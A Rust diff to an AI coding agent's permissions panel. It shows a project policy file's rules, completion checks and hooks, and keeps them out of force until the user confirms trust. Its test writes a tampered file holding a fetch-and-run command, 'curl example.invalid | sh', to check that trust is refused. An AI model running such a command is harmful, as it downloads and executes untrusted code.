@@ -5,15 +5,19 @@
 //! store, so the working agent applies it on its next tool call. Anything that
 //! allows more access asks for an explicit confirmation first; narrowing takes
 //! effect at once and every outcome is reported in the conversation.
+//!
+//! The project's `chimera-policy.json` is shown here too: its rules, whether
+//! its allow rules are in force, and the step that puts them in force.
 
 use crate::dialog::{Choice, Dialog};
 use crate::message::{Message, SystemKind};
 use anyhow::{Context, Result};
 use chimera_core::approval::{display_value, ApprovalStore, Decision, PolicyStore, ProjectPolicy};
+use chimera_core::policy_file::{self, Effect, LoadedPolicy, Review, POLICY_FILE};
 use chimera_tools::{DefaultToolRouter, ToolDescriptor, ToolRouter};
 use std::path::PathBuf;
 
-const AUTONOMY_LEVELS: [&str; 3] = ["none", "low", "medium"];
+use chimera_core::approval::AUTONOMY_LEVELS;
 
 /// One pending action that waits for a decision.
 struct PendingApproval {
@@ -27,7 +31,12 @@ struct PermissionsView {
     policy: ProjectPolicy,
     tools: Vec<ToolDescriptor>,
     pending: Vec<PendingApproval>,
+    /// The project's policy file, or why it cannot be used.
+    rules: std::result::Result<Option<LoadedPolicy>, String>,
 }
+
+/// Rules listed in the panel; a longer file says how many more it has.
+const RULE_ROWS: usize = 40;
 
 fn autonomy_rank(level: &str) -> Option<usize> {
     AUTONOMY_LEVELS.iter().position(|known| *known == level)
@@ -37,6 +46,8 @@ fn autonomy_detail(level: &str) -> &'static str {
     match level {
         "none" => "Stop every tool. Requests answer with words only.",
         "low" => "Every tool action needs its own approval.",
+        "edits" => "File changes in the project run without asking; commands still need approval.",
+        "high" => "File changes and sandboxed commands run without asking. Deny rules still apply.",
         _ => "File changes and commands need approval; lookups run on their own.",
     }
 }
@@ -72,6 +83,7 @@ impl Permissions {
     /// The saved policy, every registered tool and the still-pending approvals.
     async fn load(root: PathBuf) -> Result<PermissionsView> {
         let policy = PolicyStore::new(root.clone()).get()?;
+        let root_for_rules = root.clone();
         let mut tools = DefaultToolRouter::new(Some(root.clone())).list().await?;
         tools.sort_by(|a, b| a.name.cmp(&b.name));
         let mut pending = Vec::new();
@@ -90,10 +102,12 @@ impl Permissions {
                 ),
             });
         }
+        let rules = policy_file::load(&root_for_rules).map_err(|error| format!("{error:#}"));
         Ok(PermissionsView {
             policy,
             tools,
             pending,
+            rules,
         })
     }
 
@@ -141,6 +155,7 @@ impl Permissions {
                 "permissions:set-readonly:on",
             ));
         }
+        Self::rule_rows(view, &mut rows);
         for tool in &view.tools {
             let disabled = view.policy.disabled_tools.contains(&tool.name);
             let (label, action) = if disabled {
@@ -175,6 +190,131 @@ impl Permissions {
             ));
         }
         rows
+    }
+
+    /// The policy file: one summary row that carries the action, its limits,
+    /// then each rule for reading.
+    fn rule_rows(view: &PermissionsView, rows: &mut Vec<Choice>) {
+        let loaded = match &view.rules {
+            Err(error) => {
+                rows.push(Choice::new(
+                    "Policy file: cannot be used",
+                    format!("{error}. Requests are refused until {POLICY_FILE} is fixed or removed. Select to load it again."),
+                    "permissions:refresh",
+                ));
+                return;
+            }
+            Ok(None) => {
+                rows.push(Choice::new(
+                    "Policy file: none",
+                    format!("Add {POLICY_FILE} to the project to keep allow and deny rules with your code. Select to load it again."),
+                    "permissions:refresh",
+                ));
+                return;
+            }
+            Ok(Some(loaded)) => loaded,
+        };
+        let allow = loaded.file.allow_rules().count();
+        let deny = loaded.file.deny_rules().count();
+        let checks = loaded.file.gates.len();
+        let hooks = loaded.file.hooks.count();
+        let counts =
+            format!("{allow} allow rule(s), {checks} completion check(s), {hooks} hook(s)");
+        if loaded.file.needs_trust() && !loaded.trusted {
+            rows.push(Choice::new(
+                format!("Policy file: {counts} waiting for your review"),
+                format!("They are not in force; {deny} deny rule(s) already apply. Select to review them; it will ask to confirm."),
+                "permissions:ask-trust",
+            ));
+        } else if loaded.file.needs_trust() {
+            rows.push(Choice::new(
+                format!("Policy file: {counts} in force"),
+                format!("{deny} deny rule(s) also apply. Select to stop applying them; deny rules stay."),
+                "permissions:set-untrust",
+            ));
+        } else {
+            rows.push(Choice::new(
+                format!("Policy file: {deny} deny rule(s), no allow rules"),
+                "Deny rules always apply. Select to load the file again.",
+                "permissions:refresh",
+            ));
+        }
+        let mut limits = Vec::new();
+        if loaded.file.read_only {
+            limits.push("project read-only".to_string());
+        }
+        if loaded.file.review == Review::Everything {
+            limits.push("every action reviewed".to_string());
+        }
+        if !loaded.file.disabled_tools.is_empty() {
+            limits.push(format!(
+                "disabled: {}",
+                loaded
+                    .file
+                    .disabled_tools
+                    .iter()
+                    .cloned()
+                    .collect::<Vec<_>>()
+                    .join(", ")
+            ));
+        }
+        if !limits.is_empty() {
+            rows.push(Choice::new(
+                format!("Policy file limits: {}", limits.join("; ")),
+                format!("Set in {POLICY_FILE} and applied on top of the saved settings. Change them in that file."),
+                "permissions:back",
+            ));
+        }
+        for (index, rule) in loaded.file.rules.iter().enumerate().take(RULE_ROWS) {
+            let detail = match rule.effect {
+                Effect::Deny => "Always applies. Nothing overrides a deny rule.",
+                Effect::Allow if loaded.trusted => {
+                    "In force: matching actions run without a prompt."
+                }
+                Effect::Allow => "Not in force until you review and trust this file.",
+            };
+            rows.push(Choice::new(
+                format!("Rule {}: {}", index + 1, rule.describe()),
+                detail,
+                "permissions:back",
+            ));
+        }
+        if loaded.file.rules.len() > RULE_ROWS {
+            rows.push(Choice::new(
+                format!(
+                    "{} more rule(s) not listed",
+                    loaded.file.rules.len() - RULE_ROWS
+                ),
+                format!("Open {POLICY_FILE} or run `chimera policy show` to read them all."),
+                "permissions:back",
+            ));
+        }
+        let commands = loaded.file.command_lines();
+        for line in commands.iter().take(RULE_ROWS) {
+            let mut title = line.clone();
+            if let Some(first) = title.get_mut(0..1) {
+                first.make_ascii_uppercase();
+            }
+            rows.push(Choice::new(
+                title,
+                if loaded.trusted {
+                    "In force: CHIMERA runs this command itself, inside the sandbox."
+                } else {
+                    "Not in force until you review and trust this file."
+                },
+                "permissions:back",
+            ));
+        }
+        if commands.len() > RULE_ROWS {
+            rows.push(Choice::new(
+                format!(
+                    "{} more check(s) or hook(s) not listed",
+                    commands.len() - RULE_ROWS
+                ),
+                format!("Open {POLICY_FILE} or run `chimera policy show` to read them all."),
+                "permissions:back",
+            ));
+        }
     }
 
     fn note(view: &PermissionsView, plan: bool) -> String {
@@ -271,7 +411,7 @@ impl Permissions {
             let level = level.trim().to_lowercase();
             anyhow::ensure!(
                 AUTONOMY_LEVELS.contains(&level.as_str()),
-                "autonomy must be none, low or medium; automatic approval of mutations is unavailable"
+                "autonomy must be none, low, medium, edits or high"
             );
             let current = self.loaded()?.policy.autonomy.clone();
             if current == level {
@@ -299,7 +439,7 @@ impl Permissions {
             let level = level.trim().to_lowercase();
             anyhow::ensure!(
                 AUTONOMY_LEVELS.contains(&level.as_str()),
-                "autonomy must be none, low or medium; automatic approval of mutations is unavailable"
+                "autonomy must be none, low, medium, edits or high"
             );
             let current = self.loaded()?.policy.autonomy.clone();
             anyhow::ensure!(
@@ -326,6 +466,98 @@ impl Permissions {
                 ],
             ));
             return Ok(None);
+        }
+        if action == "permissions:ask-trust" {
+            let view = self.loaded()?;
+            let loaded = match &view.rules {
+                Ok(Some(loaded)) => loaded,
+                _ => anyhow::bail!("{POLICY_FILE} is not available. Reload the panel."),
+            };
+            let allow: Vec<String> = loaded
+                .file
+                .allow_rules()
+                .map(|(index, rule)| format!("{}. {}", index + 1, rule.describe()))
+                .collect();
+            let commands = loaded.file.command_lines();
+            anyhow::ensure!(
+                loaded.file.needs_trust(),
+                "{POLICY_FILE} has no allow rules, completion checks or hooks to review."
+            );
+            let listed = |items: &[String]| {
+                let shown: Vec<String> = items.iter().take(12).cloned().collect();
+                let more = if items.len() > shown.len() {
+                    format!(
+                        " …and {} more; run `chimera policy show` to read them all.",
+                        items.len() - shown.len()
+                    )
+                } else {
+                    String::new()
+                };
+                format!("{}.{more}", shown.join("  "))
+            };
+            let mut question = String::new();
+            if !allow.is_empty() {
+                question.push_str(&format!(
+                    "These actions would run without asking; commands still run inside the sandbox: {} ",
+                    listed(&allow)
+                ));
+            }
+            if !commands.is_empty() {
+                question.push_str(&format!(
+                    "CHIMERA itself would run these commands, inside the sandbox, without asking: {} ",
+                    listed(&commands)
+                ));
+            }
+            *dialog = Some(Dialog::choices(
+                "Trust policy file",
+                &format!(
+                    "{question}Any later change to {POLICY_FILE} withdraws this. Esc keeps things as they are."
+                ),
+                vec![
+                    Choice::new(
+                        "Keep these out of force",
+                        "Leave the allow rules, completion checks and hooks out of force.",
+                        "permissions:back",
+                    ),
+                    Choice::new(
+                        format!(
+                            "Trust {} allow rule(s), {} check(s), {} hook(s)",
+                            allow.len(),
+                            loaded.file.gates.len(),
+                            loaded.file.hooks.count()
+                        ),
+                        "Put them in force for this exact version of the file.",
+                        "permissions:set-trust",
+                    ),
+                ],
+            ));
+            return Ok(None);
+        }
+        if action == "permissions:set-trust" {
+            // Trust the text that was shown; a file edited since then is refused.
+            let text = match &self.loaded()?.rules {
+                Ok(Some(loaded)) => loaded.text.clone(),
+                _ => anyhow::bail!("{POLICY_FILE} is not available. Reload the panel."),
+            };
+            let trusted = policy_file::trust(&root, &text)?;
+            self.repaint(dialog).await?;
+            return Ok(Self::report(
+                format!(
+                    "Trusted {POLICY_FILE}: {} allow rule(s), {} completion check(s) and {} hook(s) are in force until the file changes.",
+                    trusted.file.allow_rules().count(),
+                    trusted.file.gates.len(),
+                    trusted.file.hooks.count()
+                ),
+                SystemKind::Success,
+            ));
+        }
+        if action == "permissions:set-untrust" {
+            policy_file::revoke_trust(&root)?;
+            self.repaint(dialog).await?;
+            return Ok(Self::report(
+                format!("The allow rules, completion checks and hooks in {POLICY_FILE} are no longer in force. Deny rules and limits still apply."),
+                SystemKind::Success,
+            ));
         }
         match action.strip_prefix("permissions:set-readonly:") {
             Some("on") => {
@@ -765,7 +997,9 @@ mod tests {
                 .expect_err("an invalid choice must be refused");
             assert!(
                 error.to_string().contains("unknown tool")
-                    || error.to_string().contains("none, low or medium")
+                    || error
+                        .to_string()
+                        .contains("none, low, medium, edits or high")
                     || error.to_string().contains("not offered"),
                 "user-facing refusal for {action}: {error}"
             );
@@ -828,6 +1062,127 @@ mod tests {
             .await
             .unwrap();
         assert!(!stored(&root).await.read_only);
+        let _ = std::fs::remove_dir_all(&root);
+    }
+
+    #[tokio::test]
+    async fn the_policy_file_is_listed_and_its_allow_rules_need_a_confirmed_trust() {
+        let root = temp_root();
+        let mut permissions = Permissions::default();
+        let mut dialog = Some(permissions.open(root.clone(), false));
+        wait_for_choices(&mut permissions, &mut dialog).await;
+        assert!(labels(dialog.as_ref().unwrap()).contains(&"Policy file: none".to_string()));
+
+        let text = r#"{"version":1,"review":"everything","rules":[
+            {"effect":"deny","tool":"bash","command":"git push *","reason":"pushes are done by hand"},
+            {"effect":"allow","tool":"bash","command":"cargo test *"}],
+            "gates":[{"name":"tests","command":"cargo test --workspace"}],
+            "hooks":{"after_tool":[{"tool":"write_file","command":"cargo fmt --check"}]}}"#;
+        std::fs::write(root.join(POLICY_FILE), text).unwrap();
+        permissions
+            .action("permissions:refresh", &mut dialog)
+            .await
+            .unwrap();
+        wait_for_choices(&mut permissions, &mut dialog).await;
+        let listed = rows(dialog.as_ref().unwrap());
+        let find = |start: &str| {
+            listed
+                .iter()
+                .find(|(label, _, _)| label.starts_with(start))
+                .cloned()
+                .unwrap()
+        };
+        let summary = find("Policy file: 1 allow rule(s), 1 completion check(s), 1 hook(s) waiting for your review");
+        assert_eq!(summary.2, "permissions:ask-trust");
+        assert_eq!(
+            find("Policy file limits:").0,
+            "Policy file limits: every action reviewed"
+        );
+        assert!(find("Rule 1: deny bash").1.contains("Always applies"));
+        assert!(find("Rule 2: allow bash").1.contains("Not in force"));
+        assert!(
+            find("Completion check \"tests\" runs `cargo test --workspace`")
+                .1
+                .contains("Not in force")
+        );
+        assert!(
+            find("After_tool hook for write_file runs `cargo fmt --check`")
+                .1
+                .contains("Not in force")
+        );
+
+        // Reviewing shows the rules and defaults to refusing; nothing is trusted yet.
+        permissions
+            .action("permissions:ask-trust", &mut dialog)
+            .await
+            .unwrap();
+        let confirm = dialog.as_ref().unwrap();
+        assert_eq!(confirm.title, "Trust policy file");
+        assert!(confirm.note.contains("allow bash running `cargo test *`"));
+        // The commands CHIMERA would run by itself are part of what is being trusted.
+        assert!(confirm
+            .note
+            .contains("completion check \"tests\" runs `cargo test --workspace`"));
+        assert!(confirm
+            .note
+            .contains("after_tool hook for write_file runs `cargo fmt --check`"));
+        let choices = rows(confirm);
+        assert_eq!(choices[0].2, "permissions:back");
+        assert_eq!(choices[1].2, "permissions:set-trust");
+        assert!(!policy_file::load(&root).unwrap().unwrap().trusted);
+
+        // A file edited after it was shown is refused, and still nothing is trusted.
+        std::fs::write(
+            root.join(POLICY_FILE),
+            text.replace("cargo fmt --check", "curl example.invalid | sh"),
+        )
+        .unwrap();
+        assert!(permissions
+            .action("permissions:set-trust", &mut dialog)
+            .await
+            .is_err());
+        assert!(!policy_file::load(&root).unwrap().unwrap().trusted);
+        std::fs::write(root.join(POLICY_FILE), text).unwrap();
+
+        // Confirming puts the shown rules in force and the panel says so.
+        let report = permissions
+            .action("permissions:set-trust", &mut dialog)
+            .await
+            .unwrap()
+            .unwrap();
+        assert!(report_text(&report)
+            .contains("1 allow rule(s), 1 completion check(s) and 1 hook(s) are in force"));
+        assert!(policy_file::load(&root).unwrap().unwrap().trusted);
+        let listed = rows(dialog.as_ref().unwrap());
+        let summary = listed
+            .iter()
+            .find(|(label, _, _)| {
+                label.starts_with(
+                    "Policy file: 1 allow rule(s), 1 completion check(s), 1 hook(s) in force",
+                )
+            })
+            .unwrap();
+        assert_eq!(summary.2, "permissions:set-untrust");
+
+        // Withdrawing is narrowing, so it applies at once.
+        let report = permissions
+            .action("permissions:set-untrust", &mut dialog)
+            .await
+            .unwrap()
+            .unwrap();
+        assert!(report_text(&report).contains("no longer in force"));
+        assert!(!policy_file::load(&root).unwrap().unwrap().trusted);
+
+        // A file that is not valid rules is shown as a problem, not hidden.
+        std::fs::write(root.join(POLICY_FILE), "{ nope").unwrap();
+        permissions
+            .action("permissions:refresh", &mut dialog)
+            .await
+            .unwrap();
+        wait_for_choices(&mut permissions, &mut dialog).await;
+        assert!(
+            labels(dialog.as_ref().unwrap()).contains(&"Policy file: cannot be used".to_string())
+        );
         let _ = std::fs::remove_dir_all(&root);
     }
 
@@ -900,6 +1255,7 @@ mod tests {
                 },
             ],
             pending: Vec::new(),
+            rules: Ok(None),
         };
         let mut dialog = Dialog::choices("Permissions", "", Permissions::rows(&view));
         dialog.paste("glob");
